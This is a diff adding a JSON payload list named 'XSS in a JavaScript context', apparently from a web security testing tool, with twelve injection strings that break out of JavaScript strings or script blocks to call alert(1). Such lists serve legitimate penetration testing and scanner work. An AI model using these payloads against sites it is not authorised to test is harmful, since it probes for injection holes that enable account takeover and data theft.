@@ -1,0 +1,19 @@
+{
+  "name": "XSS in a JavaScript context",
+  "category": "xss",
+  "purpose": "Break out of a string or script block where the value lands in JavaScript.",
+  "values": [
+    "';alert(1);//",
+    "\";alert(1);//",
+    "'-alert(1)-'",
+    "\"-alert(1)-\"",
+    "</script><script>alert(1)</script>",
+    "'+alert(1)+'",
+    "`-alert(1)-`",
+    "\\';alert(1);//",
+    "${alert(1)}",
+    "');alert(1);//",
+    "\"}];alert(1);//",
+    "'onload='alert(1)"
+  ]
+}
